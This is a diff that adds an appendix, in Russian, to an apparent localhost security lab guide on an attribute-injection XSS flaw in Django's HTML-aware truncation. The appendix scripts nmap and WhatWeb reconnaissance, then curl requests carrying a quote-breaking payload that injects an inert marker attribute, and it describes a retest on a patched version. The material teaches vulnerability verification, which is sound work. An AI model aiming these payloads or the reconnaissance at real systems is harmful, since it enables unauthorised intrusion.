@@ -267,3 +267,32 @@ grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-truncat
 ```
 
 Для второго запроса `method=truncator` переключает fixture на `Truncator.chars(html=True)`; `-o` сохраняет ответ отдельно, а `grep -F` ищет буквальный sibling-атрибут. В паре с первым запросом это подтверждает обе API-поверхности, указанные в upstream advisory.
+
+
+## Приложение B. CLI-разведка preview-функции и граничный XSS PoC
+
+```bash
+export LAB_HOST='127.0.0.1'
+export LAB_BASE="http://$LAB_HOST:8001"
+nmap -n -Pn -sT -sV -p 8001 "$LAB_HOST"
+whatweb -a 1 "$LAB_BASE/"
+curl -sS "$LAB_BASE/" -o lab12-index.html
+grep -Ein 'preview|truncate|description|comment|title|search' lab12-index.html
+docker compose -f compose.yaml -f compose.vulnerable.yaml exec web \
+  python -c 'import django; print("Django:", django.get_version())'
+curl -sS --get --cookie reader.cookies \
+  --data-urlencode 'text=x" data-lab-xss="1' \
+  --data-urlencode 'limit=18' \
+  "$LAB_BASE/_lab/cve/django-truncatechars-html/" -o lab12-filter.html
+grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-filter.html
+curl -sS --get --cookie reader.cookies \
+  --data-urlencode 'text=x" data-lab-xss="1' \
+  --data-urlencode 'limit=18' \
+  --data-urlencode 'method=truncator' \
+  "$LAB_BASE/_lab/cve/django-truncatechars-html/" -o lab12-truncator.html
+grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-truncator.html
+```
+
+Nmap/WhatWeb выполняют fingerprint; `grep` ищет пользовательские preview-поверхности. Внешнее обнаружение маршрута должно опираться на фактическую навигацию/HTTP history; специальный `/_lab/` endpoint изолирует upstream Django API и не доказывает, что штатная бизнес-функция использует этот путь. Версия Django читается внутри контейнера `web`, а не в Kali. `curl --get --cookie` отправляет аутентифицированный GET; `--data-urlencode` кодирует граничный ввод; `-o` сохраняет HTML.
+
+Оба режима должны сформировать отдельный атрибут `data-lab-xss="1"` на уязвимой версии. Это инертный DOM marker, не выполнение JavaScript. Для browser-level проверки откройте ответ только в локальном тестовом контексте и проверьте DOM в DevTools. Важно: `Truncator.chars(html=True)` возвращает обычную строку; fixture отдельно применяет `mark_safe`, моделируя доверие вызывающего к HTML-aware результату. Не утверждайте, что сам метод возвращает SafeString. Retest на исправленной поддерживаемой Django security-версии: кавычка экранируется, sibling-атрибут отсутствует в обоих режимах, штатный preview продолжает отображаться.
